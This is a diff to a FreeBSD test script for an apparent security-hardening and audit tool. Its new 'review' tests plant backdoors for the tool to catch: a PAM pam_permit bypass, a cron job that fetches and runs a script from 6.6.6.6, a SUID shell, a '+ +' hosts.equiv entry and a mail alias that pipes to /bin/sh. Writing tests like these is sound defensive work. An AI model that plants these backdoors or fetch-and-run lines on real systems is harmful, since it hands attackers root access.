@@ -51,7 +51,7 @@ users() {
 }
 
 auth() {
-  conf ssh; cp /etc/pam.d/su /root/su.pam; echo 'auth sufficient pam_permit.so' > /etc/pam.d/su.new; cat /etc/pam.d/su >> /etc/pam.d/su.new; cat /etc/pam.d/su.new > /etc/pam.d/su; rm /etc/pam.d/su.new
+  conf ssh; echo 'Root!Pass2026x' | pw usermod root -h 0; cp /etc/pam.d/su /root/su.pam; echo 'auth sufficient pam_permit.so' > /etc/pam.d/su.new; cat /etc/pam.d/su >> /etc/pam.d/su.new; cat /etc/pam.d/su.new > /etc/pam.d/su; rm /etc/pam.d/su.new
   check "(plant) bob becomes root without a password" sh -c 'su bob -c "su root -c id" < /dev/null | grep -q uid=0'
   audit auth; check "audit reports the PAM backdoor" out 'CRITICAL.*pam.d/su'
   check "stock PAM files give no alarm" test "$(grep -c 'PAM' "$OUT")" -le 2
@@ -165,6 +165,7 @@ files() {
 }
 
 packages() {
+  echo 'Root!Pass2026x' | pw usermod root -h 0
   command -v visudo > /dev/null && command -v doas > /dev/null || { echo "SKIP packages (sudo and doas are not installed)"; return; }
   conf ssh; D=/usr/local/etc/sudoers.d; mkdir -p $D /opt/x
   echo "#$(id -u bob) ALL=(ALL) NOPASSWD: ALL" > $D/a; echo 'bob ALL=(ALL) NOPASSWD: /usr/bin/id, NOPASSWD: /usr/bin/true' > $D/b
@@ -196,8 +197,94 @@ safety() {
   check "...and the run stops" out 'Could not back up'
 }
 
+review() {
+  # The findings of an independent review: each of these went wrong in the first version
+  conf ssh; echo 'Root!Pass2026x' | pw usermod root -h 0
+  stock=/var/db/etcupdate/current/etc
+  sed -i '' 's/^auth.*pam_unix.*/auth required pam_permit.so/' /etc/pam.d/system
+  check "(plant) su works without a password" sh -c 'su alice -c "su root -c id" < /dev/null | grep -q uid=0'
+  printf 'default:\\\n\t:priority=0:maxproc=100:umask=022:\\\n\t:passwd_format=md5:\nother:\\\n\t:umask=002:\n' > /etc/login.conf; cap_mkdb /etc/login.conf
+  apply auth
+  check "a replaced PAM line: su asks for a password again" no sh -c 'su alice -c "su root -c id" < /dev/null | grep -q uid=0'
+  check "...and the login check is there" grep -qE '^auth.*required.*pam_unix' /etc/pam.d/system
+  check "other settings on a login.conf line are kept" grep -q 'maxproc=100' /etc/login.conf
+  check "other login classes are left alone" grep -q 'umask=002' /etc/login.conf
+  check "login.conf has the new values" sh -c 'su -l bob -c umask | grep -q 27'
+  cat $stock/login.conf > /etc/login.conf; cap_mkdb /etc/login.conf
+
+  pw usermod root -h -; pw usermod alice -w none 2> /dev/null || sed -i '' 's/^alice:[^:]*:/alice::/' /etc/master.passwd && pwd_mkdb -p /etc/master.passwd
+  cat $stock/pam.d/system > /etc/pam.d/system
+  sh "$S" --apply --yes --config "$CONF" --only auth < /dev/null > "$OUT" 2>&1
+  check "--yes keeps nullok while an admin has no password" grep -qE '^auth.*nullok' /etc/pam.d/system
+  check "...and says why" out 'Not changed: these accounts could not log in.*alice'
+  echo 'Good!Pass2026x' | pw usermod alice -h 0; echo 'Root!Pass2026x' | pw usermod root -h 0
+
+  echo '* * * * * /usr/bin/fetch -qo - http://6.6.6.6/x | sh' > /root/ct; pw useradd mallory -m; crontab -u mallory /root/ct; echo mail > /var/mail/mallory
+  apply users
+  check "crontab of a deleted user is shown" out '6\.6\.6\.6'
+  undo; check "--undo brings back crontab, mailbox and account" sh -c 'test -s /var/cron/tabs/mallory && test -s /var/mail/mallory && pw usershow mallory'
+  pw userdel mallory
+
+  pw usermod bob -d /; pw useradd carol -d /tmp -s /bin/sh
+  sh "$S" --apply --yes --config "$CONF" --only permissions < /dev/null > "$OUT" 2>&1
+  check "a home of / or /tmp does not close the system" test "$(stat -f %Lp /)$(stat -f %Mp%Lp /tmp)" = 7551777
+  check "...but is reported" out 'system directory / as home'
+  pw usermod bob -d /home/bob; pw userdel carol
+
+  dd if=/dev/zero of=/root/md.img bs=1m count=20 2> /dev/null; md=$(mdconfig -f /root/md.img); newfs "/dev/$md" > /dev/null; mkdir -p /srv; mount "/dev/$md" /srv; cp /bin/sh /srv/.x; chmod 4755 /srv/.x
+  audit permissions; check "a SUID shell on another disk is found" out 'CRITICAL.*/srv/.x'
+  umount /srv; mdconfig -d -u "$md"
+
+  check "SSH is noticed without SSH_CONNECTION (sudo, su)" env -u SSH_CONNECTION sh -c "CCP_LIB=1 . $S; in_ssh"
+  mkdir -p /etc/ssh/sshd_config.d; echo 'PermitEmptyPasswords yes' > /etc/ssh/sshd_config.d/00.conf; cp /etc/ssh/sshd_config /root/sshd.keep
+  { echo 'Include /etc/ssh/sshd_config.d/*.conf'; cat /root/sshd.keep; } > /etc/ssh/sshd_config
+  apply ssh; check "a setting from an included file is not called FIXED" out 'HIGH.*permitemptypasswords=yes|HIGH.*PermitEmptyPasswords=yes'
+  check "...no FIXED" no out '^\[FIXED\].*Hardened'
+  cat /root/sshd.keep > /etc/ssh/sshd_config; rm /etc/ssh/sshd_config.d/00.conf; service sshd reload > /dev/null
+
+  printf 'block all\npass quick all\n' > /etc/pf.conf; kldload pf 2> /dev/null; sysrc pf_enable=YES > /dev/null; pfctl -ef /etc/pf.conf 2> /dev/null
+  audit firewall; check "pf that lets everything in is reported" out 'HIGH.*lets everything in'
+  pfctl -d 2> /dev/null; sysrc pf_enable=NO > /dev/null; apply firewall
+  check "pf is on" sh -c 'pfctl -s info | grep -q "Status: Enabled"'
+  undo; check "--undo turns pf off although pf.conf existed" sh -c 'pfctl -s info | grep -q "Status: Disabled"'
+  check "--undo brings the old pf.conf back" grep -q 'pass quick all' /etc/pf.conf; rm /etc/pf.conf
+
+  conf 'ssh ftp'; echo 'ftp stream tcp nowait root /usr/libexec/ftpd ftpd -l' >> /etc/inetd.conf; echo 'daytime stream tcp nowait root internal' >> /etc/inetd.conf
+  sysrc inetd_enable=YES > /dev/null; service inetd start > /dev/null; echo 'rpcbind_enable="YES"' > /etc/rc.conf.local
+  apply services
+  check "inetd stays on for a critical ftp" service inetd onestatus
+  check "...with only that line" test "$(grep -vcE '^(#|$)' /etc/inetd.conf)" = 1
+  check "no false alarm about jails" no out 'jail is on'
+  undo; check "--undo covers rc.conf.local" grep -q 'YES' /etc/rc.conf.local; rm /etc/rc.conf.local
+  service inetd stop > /dev/null; sysrc inetd_enable=NO > /dev/null; conf ssh
+
+  chmod 666 /etc/rc.conf; printf '%s' "$(cat /etc/crontab; echo '1 1 * * * root /usr/bin/updatectl -q')" > /etc/crontab; chmod 666 /etc/crontab
+  audit backdoors; check "added jobs in /etc/crontab are shown" out 'updatectl'
+  apply permissions,services,logging
+  undo; check "--undo keeps modes when a file was also edited" test "$(stat -f %Lp /etc/rc.conf /etc/crontab | tr '\n' ' ')" = '666 666 '
+  chmod 644 /etc/rc.conf /etc/crontab
+  # shellcheck disable=SC1090,SC2034
+  ( CCP_LIB=1; . "$S"; BK=/root/bk; MANIFEST=/root/man; REPORT=/root/rep; TMP=/root; mkdir -p $BK; : > $MANIFEST; add_line /etc/crontab '# new' )
+  check "a line is added after a file without a final newline" sh -c 'tail -n 2 /etc/crontab | head -n 1 | grep -q "updatectl -q$"'
+  cat $stock/crontab > /etc/crontab
+
+  echo '+ +' > /etc/hosts.equiv; echo 'evil: "|/bin/sh"' >> /etc/mail/aliases
+  audit backdoors; check "hosts.equiv is reported" out 'CRITICAL.*hosts.equiv'; check "a program in the mail aliases is reported" out 'aliases that start'
+  rm /etc/hosts.equiv; sed -i '' '/^evil/d' /etc/mail/aliases
+
+  printf 'AUTHORIZED_ADMINS="alice"   # the captain\nAUTHORIZED_USERS=bob # member\nCRITICAL_SERVICES="ssh"\n' > "$CONF"
+  audit users; check "comments after the lists are ignored" no out 'Unauthorized user: (alice|bob)|captain|member'
+  printf 'AUTHORIZED_ADMINS="ali;ce"\n' > "$CONF"; sh "$S" --audit --config "$CONF" --only users > "$OUT" 2>&1; check "a name that cannot be right stops the run" test $? = 1
+  if command -v visudo > /dev/null; then
+    conf ssh; pw groupadd sudo -M bob; printf ' bob ALL=(ALL) ALL\n%%sudo ALL=(ALL) ALL\n' > /usr/local/etc/sudoers.d/x; chmod 440 /usr/local/etc/sudoers.d/x
+    apply sudo; check "indented sudo rules and %sudo are disabled" sh -c 'sudo -l -U bob | grep -q "not allowed"'
+    echo 'alice ALL=(ALL) NOPASSWD: ALL' > /usr/local/etc/sudoers.d/x; pw usermod alice -h -
+    sh "$S" --apply --yes --config "$CONF" --only sudo < /dev/null > "$OUT" 2>&1; check "--yes: an admin without a password keeps sudo" sh -c 'su -m alice -c "sudo -n id -u" | grep -qx 0'
+  fi
+}
+
 setup
 # shellcheck disable=SC2048
-for g in ${*:-users auth permissions firewall ssh services kernel backdoors files packages safety}; do echo "== $g"; $g; done
+for g in ${*:-users auth permissions firewall ssh services kernel backdoors files packages safety review}; do echo "== $g"; $g; done
 echo "FreeBSD $(freebsd-version): $P passed, $F failed"
 [ $F -eq 0 ]
